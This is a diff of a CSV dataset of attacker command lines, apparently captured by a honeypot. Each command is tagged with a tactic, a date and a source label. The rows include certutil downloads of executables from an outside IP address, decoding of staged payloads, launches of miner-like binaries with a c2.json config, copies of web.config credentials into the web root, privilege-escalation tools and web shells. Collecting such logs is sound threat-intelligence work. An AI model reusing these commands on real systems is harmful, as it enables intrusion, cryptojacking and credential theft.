 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w82d5a.cmd""",execution,1,1,2026-12-26,2026-12-26,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w867ad.cmd""",execution,1,1,2026-12-26,2026-12-26,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w8849a.cmd""",execution,1,1,2026-12-27,2026-12-27,canned
@@ -8510,6 +8523,8 @@ C:\Windows\Temp\n1.exe aa bb,other,1,1,2026-12-28,2026-12-28,canned
 "C:\Windows\Temp\ps64.exe -c ""cmd /c whoami > C:\Windows\Temp\sysps.txt""",discovery,1,1,2026-12-28,2026-12-28,canned
 "C:\Windows\Temp\ps64.exe -c ""cmd /c whoami""",discovery,1,1,2026-12-27,2026-12-27,canned
 "C:\Windows\Temp\psl.exe -c ""cmd /c whoami""",discovery,1,1,2026-12-27,2026-12-27,canned
+C:\Windows\Temp\sw1.bat,other,1,1,2026-12-28,2026-12-28,canned
+C:\Windows\Temp\sw2.bat,other,1,1,2026-12-28,2026-12-28,canned
 C:\Windows\Temp\t1x.exe hello world,other,1,1,2026-12-28,2026-12-28,canned
 "C:\Windows\Temp\w11gp.exe -cmd ""cmd /c whoami > C:\Windows\Temp\gpw.txt"" 2>&1",discovery,1,1,2026-12-27,2026-12-27,canned
 "C:\Windows\Temp\w11gp.exe -cmd ""cmd /c whoami > C:\Windows\Temp\gpw.txt"" 2>&1 & timeout /t 2 /nobreak >nul & type C:\Windows\Temp\gpw.txt",discovery,1,1,2026-12-27,2026-12-27,canned
@@ -8528,6 +8543,7 @@ C:\inetpub\wwwroot\gp16.exe -cmd whoami,discovery,1,1,2026-12-27,2026-12-27,agen
 C:\inetpub\wwwroot\mn.exe,other,1,1,2026-12-28,2026-12-28,canned
 C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-27,2026-12-27,llm
 C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
+attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w00761.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w0151c.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w0193d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -8538,6 +8554,7 @@ C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w036b0.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w04557.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w057a5.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w05ee8.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w07acb.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-24,2026-12-24,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w09174.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w0b35d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -8619,6 +8636,7 @@ C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w62eb2.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w68def.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w6b195.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w6c91d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w6cae0.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w6df6c.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w70f40.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
@@ -8642,6 +8660,7 @@ C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7eddc.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7f2e5.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7f31e.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w828ae.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w82d5a.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w84bff.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w85dbf.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -8715,6 +8734,7 @@ C:inetpubwwwrootgp16.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\we4c78.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\we772e.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\we7f3f.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wea2cb.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wef03f.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wf0e9f.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wf30ff.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -8740,7 +8760,10 @@ certutil -decode C:\Windows\Temp\mn.b64 C:\Windows\Temp\mn.exe,download,1,1,2026
 certutil -decode C:\Windows\Temp\n3.b64 C:\Windows\Temp\natadm.exe,download,1,1,2026-12-28,2026-12-28,canned
 certutil -decode C:\Windows\Temp\np.exe.cab.b64 C:\Windows\Temp\np.exe.cab > C:\Windows\Temp\n218616e0.txt 2>&1,download,1,1,2026-12-25,2026-12-25,canned
 certutil -decode C:\Windows\Temp\ps64.b64 C:\Windows\Temp\ps64.exe,download,1,1,2026-12-28,2026-12-28,canned
+certutil -decode C:\Windows\Temp\sw1.b64 C:\Windows\Temp\sw1.bat,download,1,1,2026-12-28,2026-12-28,canned
+certutil -decode C:\Windows\Temp\sw2.b64 C:\Windows\Temp\sw2.bat,download,1,1,2026-12-28,2026-12-28,canned
 certutil -decode C:\Windows\Temp\t1.b64 C:\Windows\Temp\t1x.exe,download,1,1,2026-12-28,2026-12-28,canned
+certutil -decode C:\Windows\Temp\wcfg_r5.b64 C:\Windows\Temp\wcfg_r5.xml,download,1,1,2026-12-28,2026-12-28,canned
 certutil -decode C:\inetpub\wwwroot\g.b64 C:\Windows\Temp\gp.exe,download,1,1,2026-12-28,2026-12-28,canned
 certutil -dump C:\Users\Public\kt3.txt,download,1,1,2026-12-27,2026-12-27,canned
 certutil -dump C:\Users\Public\wr6.out,download,1,1,2026-12-27,2026-12-27,canned
@@ -8751,6 +8774,8 @@ certutil -dump C:\Windows\Temp\w11gp.exe | more,download,1,1,2026-12-27,2026-12-
 certutil -dump C:\Windows\Temp\w11gp3.exe,download,1,1,2026-12-27,2026-12-27,llm
 certutil -encodehex C:\Users\Public\wr4.out,download,1,1,2026-12-27,2026-12-27,canned
 "certutil -hashfile ""C:\Windows\TEMP\chunkdyn_560bf298.bin"" SHA256",download,1,1,2026-12-26,2026-12-26,canned
+"certutil -hashfile ""C:\Windows\TEMP\mkprobe_lpe.bin"" SHA256",download,1,1,2026-12-28,2026-12-28,canned
+"certutil -hashfile ""C:\Windows\TEMP\mkprobe_lpe2.bin"" SHA256",download,1,1,2026-12-28,2026-12-28,canned
 "certutil -hashfile ""C:\Windows\Temp\efp.exe"" MD5",download,1,1,2026-12-27,2026-12-27,canned
 "certutil -hashfile ""C:\Windows\Temp\gsys.exe"" MD5",download,1,1,2026-12-27,2026-12-27,canned
 "certutil -hashfile ""C:\Windows\Temp\ps32.exe"" MD5",download,1,1,2026-12-27,2026-12-27,canned
@@ -8763,6 +8788,7 @@ certutil -hashfile C:\Users\Public\JuicyPotatoNG.exe MD5,download,1,1,2026-12-27
 certutil -hashfile C:\Users\Public\PrintSpoofer64.exe MD5,download,1,1,2026-12-27,2026-12-27,canned
 certutil -hashfile C:\Windows\TEMP\chunk64.bin SHA256,download,1,1,2026-12-26,2026-12-26,canned
 certutil -hashfile C:\Windows\TEMP\cmdb64test.bin SHA256,download,1,1,2026-12-26,2026-12-26,canned
+certutil -hashfile C:\Windows\TEMP\mkv4_installer.exe SHA256,download,1,1,2026-12-28,2026-12-28,canned
 certutil -hashfile C:\Windows\Temp\gp16.exe MD5 & dir C:\Windows\Temp\gp16.exe,download,1,1,2026-12-27,2026-12-27,canned
 certutil -hashfile C:\Windows\Temp\hello.exe MD5,download,1,1,2026-12-27,2026-12-27,canned
 certutil -hashfile C:\Windows\Temp\jpgh.exe MD5,download,1,1,2026-12-28,2026-12-28,canned
@@ -8773,7 +8799,11 @@ certutil -hashfile C:\Windows\Temp\psl.exe MD5,download,1,1,2026-12-27,2026-12-2
 certutil -hashfile C:\Windows\Temp\w11gp.exe MD5,download,1,1,2026-12-27,2026-12-27,canned
 certutil -hashfile C:\Windows\Temp\w11gp2.exe MD5,download,1,1,2026-12-27,2026-12-27,canned
 certutil -hashfile C:\Windows\Temp\w11gp3.exe MD5,download,1,1,2026-12-27,2026-12-27,canned
+certutil -hashfile C:\Windows\Temp\wcfg_r5.xml SHA256,download,1,1,2026-12-28,2026-12-28,canned
 certutil -hashfile C:\inetpub\wwwroot\gp16.exe MD5,download,1,1,2026-12-27,2026-12-27,canned
+certutil -hashfile C:\inetpub\wwwroot\web.config SHA256,download,1,1,2026-12-28,2026-12-28,canned
+certutil -hashfile C:\inetpub\wwwroot\web.config.bak_csai_20261228 SHA256,download,1,1,2026-12-28,2026-12-28,canned
+certutil -hashfile C:\inetpub\wwwroot\web.config_r5new.config SHA256,download,1,1,2026-12-28,2026-12-28,canned
 certutil -urlcache -f http://192.3.73.153/zdl/probe.txt C:\Windows\Temp\pr13.txt 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx,download,1,1,2026-12-24,2026-12-24,canned
 certutil -urlcache -f http://192.3.73.153/zdl/w3_mcbuilder.exe C:\Windows\Temp\dt_mcb.exe 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx,download,1,1,2026-12-24,2026-12-24,canned
 certutil -urlcache -f http://192.3.73.153/zdl/w3_mcbuilder.exe C:\Windows\Temp\dt_mcb.exe 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx,download,1,1,2026-12-24,2026-12-24,canned
@@ -9451,6 +9481,8 @@ copy /y C:\Windows\Temp\mn.exe C:\inetpub\wwwroot\mn.exe,other,1,1,2026-12-28,20
 copy /y C:\inetpub\wwwroot\adm1.w C:\inetpub\wwwroot\adm1.aspx,other,1,1,2026-12-28,2026-12-28,canned
 copy /y C:\inetpub\wwwroot\bin\Tools.dll C:\inetpub\wwwroot\bin\Tools2.dll,other,1,1,2026-12-28,2026-12-28,canned
 copy /y C:\inetpub\wwwroot\web.config C:\Windows\Temp\web.config.bak,credential access,1,1,2026-12-28,2026-12-28,canned
+copy /y C:\inetpub\wwwroot\web.config C:\inetpub\wwwroot\_sqlwtest.txt,credential access,1,1,2026-12-28,2026-12-28,canned
+copy /y C:\inetpub\wwwroot\web.config C:\inetpub\wwwroot\web.config.bak_csai_20261228,credential access,1,1,2026-12-28,2026-12-28,canned
 copy /y \\DEN-FS-01\Infra\Procedures.docx C:\Users\Public\pro.docx,other,1,1,2026-12-27,2026-12-27,canned
 copy C:\Windows\System32\whoami.exe C:\Windows\Temp\who.exe & C:\Windows\Temp\who.exe,discovery,1,1,2026-12-27,2026-12-27,canned
 copy C:\Windows\Temp\gp16.exe C:\inetpub\wwwroot\gp16.exe & dir C:\inetpub\wwwroot\gp16.exe,discovery,1,1,2026-12-27,2026-12-27,canned
@@ -9504,7 +9536,6 @@ del /f /q C:\Windows\Temp\ps64.b64 2>nul,other,1,1,2026-12-27,2026-12-27,canned
 del /f /q C:\Windows\Temp\psl.b64 2>nul,other,1,1,2026-12-27,2026-12-27,canned
 del /f /q C:\inetpub\wwwroot\rca090b050.ps1,other,1,1,2026-12-24,2026-12-24,canned
 del /f /q C:\inetpub\wwwroot\rcf38a4cbd.ps1,other,1,1,2026-12-24,2026-12-24,canned
-del /q C:\Users\Public\Sync.exe,other,1,1,2026-12-28,2026-12-28,canned
 del /q C:\inetpub\wwwroot\g.b64,other,1,1,2026-12-27,2026-12-27,canned
 del /q C:\inetpub\wwwroot\s?.txt </dev/null,other,1,1,2026-12-27,2026-12-27,canned
 del /q C:\inetpub\wwwroot\z2.ps1,other,1,1,2026-12-27,2026-12-27,canned
@@ -9597,8 +9628,11 @@ del C:\inetpub\wwwroot\t1.aspx,other,1,1,2026-12-28,2026-12-28,canned
 del C:\inetpub\wwwroot\t1.aspx C:\inetpub\wwwroot\t2.aspx C:\inetpub\wwwroot\t3.aspx C:\inetpub\wwwroot\t4.aspx C:\inetpub\wwwroot\t5.aspx C:\inetpub\wwwroot\t6.aspx C:\inetpub\wwwroot\x2.aspx C:\inetpub\wwwroot\adm1.aspx C:\inetpub\wwwroot\adm1.w C:\inetpub\wwwroot\mn.exe,other,1,1,2026-12-28,2026-12-28,canned
 del C:\inetpub\wwwroot\t2.aspx,other,1,1,2026-12-28,2026-12-28,canned
 del C:\inetpub\wwwroot\x2.aspx.tmp,other,1,1,2026-12-28,2026-12-28,canned
+"dir ""C:\Windows\TEMP\mkprobe_lpe.bin""",discovery,1,1,2026-12-28,2026-12-28,canned
+"dir ""C:\Windows\TEMP\mkprobe_lpe2.bin""",discovery,1,1,2026-12-28,2026-12-28,canned
 "dir ""C:\Windows\TEMP\mkv4_installer.exe""",discovery,1,1,2026-12-26,2026-12-26,canned
 "dir ""C:\Windows\TEMP\mkv4_lpe.exe""",discovery,1,1,2026-12-26,2026-12-26,canned
+dir /a C:\inetpub\wwwroot,discovery,1,1,2026-12-28,2026-12-28,canned
 dir /ad /b C:,discovery,1,1,2026-12-27,2026-12-27,canned
 "dir /b ""C:\inetpub\wwwroot"" > C:\Windows\Temp\nms102488.txt 2>&1",discovery,1,1,2026-12-26,2026-12-26,canned
 "dir /b ""C:\inetpub\wwwroot"" > C:\Windows\Temp\nms117461.txt 2>&1",discovery,1,1,2026-12-26,2026-12-26,canned
@@ -9728,6 +9762,7 @@ dir C:\Windows\System32\sqlcmd.exe,discovery,1,1,2026-12-27,2026-12-27,canned
 "dir C:\Windows\TEMP\ | findstr /i ""syswap w10 wincmd tst"" & echo ---- & dir C:\Windows\TEMP\*.exe 2>&1 & echo END",discovery,1,1,2026-12-28,2026-12-28,canned
 "dir C:\Windows\TEMP\ | findstr /i ""wdi wd.hb sw"" & echo ---- & dir C:\Windows\TEMP\syswap* & echo END 2>&1",discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\Windows\TEMP\core.log C:\Windows\TEMP\*.log C:\Windows\System32\core.log C:\Windows\SysWOW64\core.log C:\Windows\core.log 2>&1 & echo END,discovery,1,1,2026-12-28,2026-12-28,canned
+dir C:\Windows\TEMP\mkv4_installer.exe,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\Windows\TEMP\sw_*.log & echo ---- & type C:\Windows\TEMP\sw_out.log & echo ---- & type C:\Windows\TEMP\sw_err.log & echo END 2>&1,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\Windows\TEMP\w10* C:\Windows\TEMP\wincmd* C:\Windows\TEMP\syswapd0* 2>&1 & echo END,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\Windows\Temp,discovery,1,1,2026-12-28,2026-12-28,canned
@@ -9759,6 +9794,7 @@ dir C:\Windows\Temp\t1b.txt,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\Windows\Temp\t1x.exe,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\Windows\Temp\w11gp.exe,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\Windows\Temp\w11gp3.exe,discovery,1,1,2026-12-27,2026-12-27,canned
+dir C:\Windows\WinSxS /b /ad | findstr /i aspnet_webadmin,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\Windows\WinSxS\*aspnet_webadmin*,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\Windows\web.config,credential access,1,1,2026-12-28,2026-12-28,canned
 dir C:\inetpub\logs,discovery,1,1,2026-12-27,2026-12-27,canned
@@ -9770,6 +9806,7 @@ dir C:\inetpub\wwwroot /b > C:\Windows\Temp\o_enj6qm.txt 2>&1,discovery,1,1,2026
 dir C:\inetpub\wwwroot>C:\Windows\Temp\d3.txt,discovery,1,1,2026-12-26,2026-12-26,canned
 dir C:\inetpub\wwwroot\*.aspx,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\inetpub\wwwroot\*.config,discovery,1,1,2026-12-28,2026-12-28,canned
+dir C:\inetpub\wwwroot\_acl_t5.txt,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\inetpub\wwwroot\_wstest.txt,discovery,1,1,2026-12-27,2026-12-27,canned
 dir C:\inetpub\wwwroot\adm1.,discovery,1,1,2026-12-28,2026-12-28,canned
 dir C:\inetpub\wwwroot\adm1.w C:\inetpub\wwwroot\adm1.aspx,discovery,1,1,2026-12-28,2026-12-28,canned
@@ -10287,6 +10324,7 @@ echo OgBEAE8ATQBBAEkATgBfAEMATwBOAFQAUgBPAEwATABFAFIAXQAgAFsALwBvAHUAdABmAGkAbAB
 echo OgBGAEkATABFAC4ASwBJAFIAQgBJAD4AIABbAC8AdABhAHIAZwBlAHQAZABvAG0AYQBpAG4AXQAgAFsALwB1ADIAdQBdACAAWwAvAHQAYQByAGcAZQB0AHUAcwBlAHIAXQAgAFsALwBzAGUAcgB2AGkAYwBlAGsAZQB5ADoAUABBAFMAUwBXAE8AUgBEAEgAQQBTAEgAXQAgAFsALwBhAHMAcgBlAHAAawBlAHkAOgBBAFM,other,1,1,2026-12-27,2026-12-27,canned
 echo OgBVAFMARQBSACAAPAAvAHIAYwA0ADoASABBAFMASAAgAHwAIAAvAGEAZQBzADIANQA2ADoASABBAFMASAA+ACAAWwAvAGQAbwBtAGEAaQBuADoARABPAE0AQQBJAE4AXQAgADwALwBpAG0AcABlAHIAcwBvAG4AYQB0AGUAdQBzAGUAcgA6AFUAUwBFAFIAIAB8ACAALwB0AGcAcwA6AEIAQQBTAEUANgA0ACAAfAAgAC8,other,1,1,2026-12-27,2026-12-27,canned
 echo PACzLQgAQAC4LQgAbACzLQgAcAC4LQgAdAC9LQgAeADCLQgAfADHLQgAgADMLQgAxACzLQgAyAC4LQgAzAC9LQgA0ADCLQgALAG4LQgAMAG9LQgANAHCLQgAOAHHLQgAPAHRLQgAQAHWLQgARAHbLQgASAHgLQgATAHlLQgAUAHqLQgAVAHvLQgAWAH0LQgAXAHRLQgAYAH5LQMAqQLiMQgArQKzLQ4A7QIAABIA8QKzLQI,other,1,1,2026-12-27,2026-12-27,canned
+echo PD94bWwgdmVyc2lvbj0iMS4wIiBlbmNvZGluZz0idXRmLTgiPz4NCjxjb25maWd1cmF0aW9uPg0KICA8YXBwU2V0dGluZ3M+DQogICAgPGFkZCBrZXk9IkFwcGxpY2F0aW9uTmFtZSIgdmFsdWU9Ik<honeypot>mUgSW50cmFuZXQiIC8+DQogIDwvYXBwU2V0dGluZ3M+DQogIDxjb25uZWN0aW9uU3RyaW5ncz4NCiA,other,1,1,2026-12-28,2026-12-28,canned
 echo PING > C:\Users\Public\ping.txt,other,1,1,2026-12-27,2026-12-27,canned
 "echo PONG & whoami & ver & echo ARCH=%PROCESSOR_ARCHITECTURE% & sc query spooler & tasklist /fi ""imagename eq spoolsv.exe"" /nh & reg query ""HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"" /v CurrentBuildNumber & reg query ""HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"" /v ProductName & reg query ""HKLM\SOFTWARE\Microsoft\NET Framework Setup\NDP\v4\Full"" /v Release & dir /b C:\Windows\Temp\efp.exe C:\Windows\Temp\ps64.exe C:\Windows\Temp\ps32.exe C:\Windows\Temp\spn.exe C:\Windows\Temp\gsys.exe C:\Windows\Temp\wdiag.exe C:\Windows\Temp\rp.exe C:\Windows\Temp\rp_upx.exe 2>&1 & if exist C:\ProgramData\Microsoft\Caches\k.aspx echo CACHES_K & if exist C:\inetpub\wwwroot\k.aspx echo WEB_K & if exist C:\Users\Public\pok.flag echo POKFLAG & echo",discovery,1,1,2026-12-27,2026-12-27,canned
 echo PmtfX0JhY2tpbmdGaWVsZAA8Y2FkZHI+a19fQmFja2luZ0ZpZWxkADxzZXFfbnVtYmVyPmtfX0JhY2tpbmdGaWVsZAA8Y2lwaGVyPmtfX0JhY2tpbmdGaWVsZAA8QXV0aGVudGljYXRvcj5rX19CYWNraW5nRmllbGQAPGF1dGhlbnRpY2F0b3I+a19fQmFja2luZ0ZpZWxkADxHZW5lcmF0b3I+a19fQmFja2luZ0ZpZWx,other,1,1,2026-12-27,2026-12-27,canned
@@ -10296,6 +10334,8 @@ echo Q1KIm1uA3NuSVVKU9x1HzOvSu5zvAz66FPG7hJcRXk34ZcJQ0/tmhXUvWMQwmiG+UPYhSD5fg/T
 echo Q29uZm9ybWFudEFycmF5Q2FsbGJhY2sAV3JpdGVDb25mb3JtYW50QXJyYXlDYWxsYmFjawBjYWxsYmFjawBOZHJEZWZlcnJhbFN0YWNrAF9zdGFjawBBdHRhY2sAUmVnaXN0cnlLZXlQZXJtaXNzaW9uQ2hlY2sAU2VydmVyQ29yckNoZWNrAENsaWVudENvcnJDaGVjawBDYWNoZWRVbmxvY2sAUGVlawBnZXRfQ2FuU2V,other,1,1,2026-12-27,2026-12-27,canned
 echo Q4gAAAEAQ4gAAAEA678AAAEA678AAAEAv3MAAAEAQ4gAAAEAQ4gAAAEA678AAAEA678AAAEAeWYAAAIAbGYAAAEAhWYAAAEAQ4gAAAEAQ4gAAAEA678AAAEA678AAAEAYz8AAAIAmaYAAAEAQ4gAAAEAQ4gAAAEA678AAAEA678AAAEASEIAAAIAmaYAAAEAQ4gAAAEAQ4gAAAEA678AAAEA678AAAEAlD8AAAIAQLsAAAM,other,1,1,2026-12-27,2026-12-27,canned
 echo QA89LhIAQQ+zLQkARA/RLRIARQ+zLQkASA/WLRIASQ+zLQkATA9bLhIATQ+zLQkAUA9CLhIAUQ+zLQkAVA/bLRIAVQ+zLQkAWA9HLgkAXA/gLQkAYA/lLQkAZA9MLgkAaA/qLQkAbA/vLQkAcA9RLgkAdA9gLg4AdQ8AAAkAeA9fLQIAeQ8rLgkAfA9lLgkAgA9qLg4AgQ8AAAkAhA9vLgIAhQ/lMQkAiA90Lg4AiQ8AAAk,other,1,1,2026-12-27,2026-12-27,canned
